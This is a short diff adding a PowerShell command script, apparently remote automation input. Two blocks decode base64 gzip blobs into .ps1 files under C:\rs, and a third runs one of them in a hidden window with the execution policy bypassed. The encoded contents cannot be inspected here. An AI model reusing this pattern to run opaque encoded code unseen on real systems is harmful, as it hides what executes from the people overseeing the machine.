@@ -1,0 +1,13 @@
+bez-zrzutu
+limit 90
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\zb.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICGZ4N2sCA3piLnBzMQCdklFv0zAQx9/zKY4oJa3Ai8ojVZFQN4SmsU0qDzxUmhz7krhJfMFxKN3gu3NJVpENwQMvF8e++9/v/nYjnaznkX0dOcwWQXThHLn3yhuyt7yDDq3Cdbwh643tMA4ivQ43b3eu3UU2DHLjQWxg3Ehli5ChVwWIr0DO5MbCm3cvl/ADbjovrruqCkw2fzH/jK0Xt9IXEOnF4gH+lDmQK71DBKk1CKHRS9VnQ8/5XHQFqtaQKKjLytgSkksII72zpPGuJt1V2IYQ/lZ/djIVcpSSouY4Ydmlnan0oDisQkguIPlyDgVWDbrHj/A8E1C6h+T6wxWH8z5cfuzDdtICfp5M42FUgaqkzvd+iWwyJw+5gklehdJyhuY0hCl9/z/y8YKVAsUW6bG2ohzEklUzcrX063hWwKyNV4MAtMqZxrfJUC3GIc7qfXsyd4sVKi+23hmbw33aaTpIe+STTyjbzqG4SfecwRszeICwcZTzW6IDhPAKoruzDXXW87h845F0OaMqfkXS2Bbi3qyYL/7fJGI09T+B+lo6HNnOp0B/QaLS0oDUfIehkyMrvhl/8vcpxWMrcSUZcMmSvwCWU5ReSQMAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\zb.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\zb.ps1').Length
+XX
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\bieg-t-s11.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICOjGN2sCA3RtcC5vaVRoR3JBSllzAGWNwUrDQBiE73mKn1Lc06bGY4qCxApBsFIFL0H53fym2ya7cXfbmBhvvlGPHjyIz+MrmNQKirdh5puZz9c3kUIUJsZ6PyKxQTCGIal1GMWHLGBjmFGh18RjRwWwDrowOjNYnKDDZEbZKkdH6WWJguCKrEuEVvcy8xdWKwb8VJsu4JNj2P8/ZSx3faX8nqw7fkZiZSz9KXqqfIQyx7oyMps76DvAxS/Lr6RKdWX93bmzW8iOdv7oYYUGlZOKfFuS6AGeAats+b7JFYFoaIlKUiua2qGqYSnzpS6wbTDd+g12b0pXqKjNpXUIffLxwuDgaC+AFq7nZIhP7xYkHDzB8Ba40q5AJ+bAbsKQwbM3OJuex5No4H0B34qKR3sBAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\bieg-t-s11.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\bieg-t-s11.ps1').Length
+XX
+ps <<XX
+Remove-Item C:\rs\out-t-s11.txt -ErrorAction Ignore; Start-Process cmd -WindowStyle Hidden -ArgumentList '/c powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\bieg-t-s11.ps1 > C:\rs\out-t-s11.txt 2>&1'; 'ruszylo'
+XX
